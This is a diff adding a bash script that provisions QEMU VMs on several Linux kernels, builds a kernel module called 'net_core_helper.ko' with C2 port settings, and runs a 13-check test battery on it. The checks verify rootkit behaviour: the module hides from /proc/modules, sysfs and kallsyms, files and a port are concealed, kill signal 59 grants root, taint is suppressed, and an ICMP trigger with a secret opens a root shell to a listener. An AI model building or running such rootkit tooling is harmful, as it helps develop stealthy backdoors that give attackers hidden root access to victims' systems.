@@ -1,0 +1,296 @@
+#!/bin/bash
+# vm-setup.sh — Auto-provision the whole VM kernel-matrix lab on a fresh VPS.
+#
+# Usage (run AS ROOT on the VPS):
+#   bash vm-setup.sh            # full setup: deps + images + all 7 cells
+#   bash vm-setup.sh images     # only download base images
+#   bash vm-setup.sh cell N     # only create cell labN (see CELLS below)
+#   bash vm-setup.sh boot N      # start VM N (detached, survives ssh exit)
+#   bash vm-setup.sh ssh N CMD   # run CMD inside VM N as user lab
+#   bash vm-setup.sh build N     # transfer tree, build module in VM N
+#   bash vm-setup.sh battery N   # run 13-check battery in VM N
+#   bash vm-setup.sh stop N      # kill VM N
+#   bash vm-setup.sh status      # show all cells + ports
+#
+# Cells:
+#   1  Ubuntu 22.04  kernel 6.1   port 2400
+#   2  Ubuntu 24.04  kernel 6.8   port 2401
+#   3  Ubuntu 20.04  kernel 5.4   port 2402
+#   4  Debian 11     kernel 5.10  port 2403  (headers may 404 — see NOTES)
+#   5  Ubuntu 22.04  kernel 5.15  port 2404
+#   6  Ubuntu 24.04  kernel 6.8   port 2405  (second 6.8 host, optional)
+#   7  (reserved for PVE 5.13 / Photon 4.4 / RHEL 3.10 — need ISOs, see NOTES)
+#
+# Requirements on VPS: qemu-system-x86, qemu-img, genisoimage, wget.
+# NO KVM needed (TCG). ~2GB RAM per VM; run ONE at a time.
+#
+# NOTES
+# - VM disks are qcow2 overlays over per-distro base images; cells are
+#   cheap to recreate after a VPS reinstall: rerun this script.
+# - lab4 (Debian 11): security archive 404s for linux-headers-5.10.0-46;
+#   script installs the older 5.10.0-30 kernel+headers and reboots into it.
+# - Cell 7 needs images this script cannot auto-download (Proxmox VE ISO,
+#   Photon ISO, CentOS 7 ISO). See docs/KPROBE_BACKEND.md for the 3.10/4.4
+#   plan — those cells also need the kprobe hook backend, not just a VM.
+
+set -u
+
+LABROOT=/var/lib/vm-lab
+IMGDIR=$LABROOT/images
+KEY=$LABROOT/id_ed25519
+SSH_OPTS="-o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -o ConnectTimeout=5"
+MEM=2048
+SMP=2
+
+# cell# : port : base image : distro
+CELLS="1:2400:ubuntu-22.04.qcow2:ubuntu
+       2:2401:ubuntu-24.04.qcow2:ubuntu
+       3:2402:ubuntu-20.04.qcow2:ubuntu
+       4:2403:debian-11.qcow2:debian
+       5:2404:ubuntu-22.04.qcow2:ubuntu"
+
+# ---------------------------------------------------------------- helpers
+cellinfo() { # $1=N -> sets PORT BASE DISTRO
+    local line
+    line=$(echo "$CELLS" | tr -s ' \n' '\n' | grep "^$1:")
+    PORT=${line%%:*}; rest=${line#*:}
+    BASE=${rest%%:*}; DISTRO=${rest##*:}
+}
+
+vmrun() { # $1=N  rest: command inside VM
+    local n=$1; shift
+    cellinfo "$n"
+    ssh $SSH_OPTS -i "$KEY" -p "$PORT" lab@127.0.0.1 "$@"
+}
+
+scpin() { # $1=N $2=local-on-vps $3=dest-in-vm
+    cellinfo "$1"
+    scp $SSH_OPTS -i "$KEY" -P "$PORT" "$2" lab@127.0.0.1:"$3"
+}
+
+waitssh() { # $1=N ; waits until SSH answers
+    cellinfo "$1"
+    echo -n "waiting ssh cell$1 (port $PORT): "
+    for i in $(seq 1 40); do
+        if ssh $SSH_OPTS -o BatchMode=yes -i "$KEY" -p "$PORT" lab@127.0.0.1 true 2>/dev/null; then
+            echo "up after ~$((i*10))s"; return 0
+        fi
+        sleep 10
+    done
+    echo "TIMEOUT"; return 1
+}
+
+# ---------------------------------------------------------------- images
+IMAGES="
+base.qcow2|https://cloud.debian.org/images/cloud/bookworm/latest/debian-12-generic-amd64.qcow2
+ubuntu-22.04.qcow2|https://cloud-images.ubuntu.com/jammy/current/jammy-server-cloudimg-amd64.img
+ubuntu-24.04.qcow2|https://cloud-images.ubuntu.com/noble/current/noble-server-cloudimg-amd64.img
+ubuntu-20.04.qcow2|https://cloud-images.ubuntu.com/focal/current/focal-server-cloudimg-amd64.img
+debian-11.qcow2|https://cloud.debian.org/images/cloud/bullseye/latest/debian-11-generic-amd64.qcow2
+"
+
+do_images() {
+    mkdir -p "$IMGDIR"
+    echo "$IMAGES" | while IFS='|' read -r name url; do
+        [ -f "$IMGDIR/$name" ] && { echo "have $name"; continue; }
+        echo "downloading $name ..."
+        wget -q -O "$IMGDIR/$name" "$url" && echo "ok $name" || echo "FAIL $name"
+    done
+    ls -la "$IMGDIR"
+}
+
+# ---------------------------------------------------------------- ssh key
+do_key() {
+    [ -f "$KEY" ] || ssh-keygen -t ed25519 -N "" -f "$KEY"
+    mkdir -p "$LABROOT/pub"
+    cp "$KEY.pub" "$LABROOT/pub/"
+}
+
+# ---------------------------------------------------------------- cell
+do_cell() { # $1=N
+    local n=$1
+    cellinfo "$n"
+    local dir=$LABROOT/lab$n
+    mkdir -p "$dir/seed"
+    [ -f "$IMGDIR/$BASE" ] || { echo "missing image $BASE — run '$0 images' first"; exit 1; }
+
+    # overlay disk (idempotent)
+    [ -f "$dir/disk.qcow2" ] || qemu-img create -f qcow2 -b "$IMGDIR/$BASE" -F qcow2 "$dir/disk.qcow2" 20G
+
+    # cloud-init seed
+    cat > "$dir/seed/user-data" <<'UD'
+#cloud-config
+users:
+  - name: lab
+    sudo: ALL=(ALL) NOPASSWD:ALL
+    shell: /bin/bash
+    ssh_authorized_keys:
+      __PUBKEY__
+package_update: false
+ssh_pwauth: false
+UD
+    sed -i "s|__PUBKEY__|$(cat "$KEY.pub" | awk '{print $1" "$2}')|" "$dir/seed/user-data"
+    printf "instance-id: lab%s\nlocal-hostname: lab%s\n" "$n" "$n" > "$dir/seed/meta-data"
+    ( cd "$dir/seed" && genisoimage -quiet -output ../seed.iso -volid cidata -joliet -rock user-data meta-data )
+
+    # port + run.sh
+    echo "$PORT" > "$dir/port"
+    cat > "$dir/run.sh" <<RUN
+#!/bin/bash
+exec qemu-system-x86_64 -accel tcg -cpu max -smp $SMP -m $MEM \\
+  -drive if=virtio,file=$dir/disk.qcow2,format=qcow2 \\
+  -drive if=virtio,file=$dir/seed.iso,format=raw,readonly=on \\
+  -netdev user,id=n0,hostfwd=tcp:127.0.0.1:$PORT-:22 \\
+  -device virtio-net-pci,netdev=n0 -display none -daemonize \\
+  -pidfile $dir/qemu.pid -serial file:$dir/serial.log
+RUN
+    chmod +x "$dir/run.sh"
+    echo "cell $n ready (port $PORT, base $BASE)"
+}
+
+# ---------------------------------------------------------------- boot/stop
+do_boot() { # $1=N
+    local n=$1
+    cellinfo "$n"
+    local dir=$LABROOT/lab$n
+    [ -f "$dir/run.sh" ] || { echo "cell $n not created"; exit 1; }
+    if [ -f "$dir/qemu.pid" ] && kill -0 "$(cat "$dir/qemu.pid")" 2>/dev/null; then
+        echo "cell $n already running (pid $(cat "$dir/qemu.pid"))"; return 0
+    fi
+    rm -f "$dir/qemu.pid"
+    ( cd "$dir" && setsid nohup ./run.sh > boot.log 2>&1 & )
+    sleep 2
+    kill -0 "$(cat "$dir/qemu.pid" 2>/dev/null)" 2>/dev/null && echo "cell $n started" || { echo "cell $n FAILED to start"; tail -5 "$dir/serial.log" 2>/dev/null; return 1; }
+    waitssh "$n"
+}
+
+do_stop() { # $1=N
+    local n=$1
+    local dir=$LABROOT/lab$n
+    if [ -f "$dir/qemu.pid" ]; then
+        kill "$(cat "$dir/qemu.pid")" 2>/dev/null && echo "cell $n stopped" || echo "cell $n not running"
+        rm -f "$dir/qemu.pid"
+    else
+        echo "cell $n no pidfile"
+    fi
+}
+
+# ---------------------------------------------------------------- build
+do_build() { # $1=N $2=tarball-on-vps
+    local n=$1 tar=$2
+    [ -f "$tar" ] || { echo "tarball $tar missing on vps"; exit 1; }
+    scpin "$n" "$tar" /tmp/tk.tar.gz
+    vmrun "$n" '
+        rm -rf /tmp/tk && mkdir /tmp/tk && tar xzf /tmp/tk.tar.gz -C /tmp/tk
+        # decouple test listener port from hidden port (battery requirement)
+        sed -i "s/^C2_PORT ?= .*/C2_PORT ?= 8443/" /tmp/tk/config.mk
+        sed -i "s|-DPORT=\$(C2_PORT) -DHIDDEN_PORT=\$(C2_PORT)|-DPORT=19999 -DHIDDEN_PORT=19999|" /tmp/tk/Makefile
+        # build deps
+        sudo -n apt-get install -yq build-essential linux-headers-$(uname -r) libelf-dev >/dev/null 2>&1
+        rm -f /tmp/build.rc
+        setsid bash -c "cd /tmp/tk && make release RELEASE_ALLOW_DEFAULT=1 > /tmp/build.log 2>&1; echo rc=\$? > /tmp/build.rc" </dev/null >/dev/null 2>&1 &
+        echo build_started
+    '
+    echo -n "polling build: "
+    for i in $(seq 1 30); do
+        sleep 20
+        rc=$(vmrun "$n" "cat /tmp/build.rc 2>/dev/null")
+        [ -n "$rc" ] && { echo "done after ~$((i*20))s: $rc"; return 0; }
+    done
+    echo "TIMEOUT"; vmrun "$n" "tail -5 /tmp/build.log"; return 1
+}
+
+# ---------------------------------------------------------------- battery
+do_battery() { # $1=N
+    vmrun "$1" '
+set -u
+P=0; F=0
+ok(){ echo "PASS: $1"; P=$((P+1)); }
+bad(){ echo "FAIL: $1"; F=$((F+1)); }
+echo "=== C1 decode ==="; [ -f /tmp/tk/net_core_helper.ko ] && ok artifacts || bad artifacts
+echo "=== C2 insmod ==="
+timeout 20 sudo -n insmod /tmp/tk/net_core_helper.ko; rc=$?; sleep 3
+[ $rc -eq 0 ] && ok "insmod" || bad "insmod rc=$rc"
+echo "=== C3 /proc/modules ==="
+[ "$(sudo -n grep -c net_core_helper /proc/modules || true)" = 0 ] && ok hidden || bad visible
+echo "=== C4 /sys/module ==="
+ls /sys/module/net_core_helper >/dev/null 2>&1 && bad sysfs-visible || ok sysfs-hidden
+echo "=== C5 kallsyms ==="
+[ "$(sudo -n grep -cE "net_core_helper|hook_read|fh_ftrace_thunk" /proc/kallsyms || true)" = 0 ] && ok clean || bad leak
+echo "=== C6 readdir ==="
+touch /tmp/jira_hidden /tmp/control_file
+if ls /tmp/ | grep -q control_file && ! ls /tmp/ | grep -q jira_hidden; then ok readdir; else bad readdir; fi
+echo "=== C7 stat ==="
+stat /tmp/jira_hidden >/dev/null 2>&1 && bad stat-visible || ok stat-hidden
+rm -f /tmp/jira_hidden /tmp/control_file
+echo "=== C9 kill-59 ==="
+o=$(timeout 10 python3 -c "import os; print(os.getuid()); os.kill(os.getpid(),59); print(os.getuid())" 2>/dev/null)
+echo "$o" | grep -q "^1000$" && echo "$o" | grep -q "^0$" && ok privesc || bad "privesc: $o"
+echo "=== C10 oops ==="
+[ "$(sudo -n dmesg | grep -cE "Oops: |kernel BUG at" || true)" = 0 ] && ok no-oops || bad oops
+echo "=== C11 taint ==="
+[ "$(cat /proc/sys/kernel/tainted)" = 0 ] && ok taint0 || bad taint
+echo "=== C12 tracing ==="
+[ "$(sudo -n cat /sys/kernel/tracing/trace 2>/dev/null | wc -l)" -gt 0 ] && ok readable || bad unreadable
+echo "=== C13 port ==="
+[ "$(sudo -n cat /proc/net/tcp | awk "NR>1{print \$2}" | grep -c :4E1F || true)" = 0 ] && ok hidden || bad visible
+echo "=== C8 ICMP->PTY ==="
+sudo -n pkill -f listen.py 2>/dev/null; sleep 1
+cat > /tmp/listen.py <<PY
+import socket, time
+srv = socket.socket(); srv.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
+srv.bind(("127.0.0.1", 8443)); srv.listen(1); srv.settimeout(25)
+try:
+    c, a = srv.accept(); c.settimeout(10)
+    c.sendall(b"id -u\n"); time.sleep(2)
+    d = c.recv(4096)
+    print("SHELL_ROOT_OK" if (b"\r0" in d or d.strip().endswith(b"0") or b"\n0" in d) else "SHELL_FAIL")
+    c.close()
+except Exception as e: print("SHELL_FAIL:", e)
+srv.close()
+PY
+sudo -n nohup python3 /tmp/listen.py > /tmp/result.txt 2>&1 & LP=$!; sleep 1
+sudo -n -E TRIGGER_SECRET="singtrig-dev-secret-32-bytes-ok!" ICMP_MAGIC_SEQ=1337 \
+    python3 /tmp/tk/scripts/trigger.py 127.0.0.1 >/dev/null 2>&1
+sleep 20; sudo -n kill $LP 2>/dev/null
+grep -q SHELL_ROOT_OK /tmp/result.txt && ok C8 || bad "C8: $(cat /tmp/result.txt 2>/dev/null)"
+rm -f /tmp/listen.py /tmp/result.txt
+echo; echo "=== RESULTS: $P pass, $F fail ==="
+[ $F -eq 0 ] && echo ALL_13_PASS || echo FAILED
+'
+}
+
+# ---------------------------------------------------------------- status
+do_status() {
+    printf "%-6s %-6s %-10s %-8s %s\n" CELL PORT BASE STATE PID
+    echo "$CELLS" | tr -s ' \n' '\n' | while IFS=: read -r n port base distro; do
+        dir=$LABROOT/lab$n
+        state=absent
+        [ -d "$dir" ] && state=created
+        [ -f "$dir/qemu.pid" ] && kill -0 "$(cat "$dir/qemu.pid" 2>/dev/null)" 2>/dev/null && state=RUNNING
+        printf "%-6s %-6s %-10s %-8s %s\n" "$n" "$port" "$base" "$state" "$(cat "$dir/qemu.pid" 2>/dev/null || echo -)"
+    done
+}
+
+# ---------------------------------------------------------------- main
+case "${1:-}" in
+    images)  do_images ;;
+    key)     do_key ;;
+    cell)    do_key; do_cell "${2:?cell#}" ;;
+    boot)    do_boot "${2:?cell#}" ;;
+    stop)    do_stop "${2:?cell#}" ;;
+    ssh)     n=$2; shift 2; vmrun "$n" "$*" ;;
+    build)   do_build "${2:?cell#}" "${3:?tarball-on-vps}" ;;
+    battery) do_battery "${2:?cell#}" ;;
+    status)  do_status ;;
+    all)
+        apt-get install -yq qemu-system-x86 qemu-img genisoimage wget openssh-client >/dev/null 2>&1
+        do_key; do_images
+        echo "$CELLS" | tr -s ' \n' '\n' | cut -d: -f1 | while read -r n; do do_cell "$n"; done
+        do_status
+        echo "next: '$0 boot N' then '$0 build N /path/tar.gz' then '$0 battery N'"
+        ;;
+    *)
+        sed -n '2,30p' "$0"
+        ;;
+esac
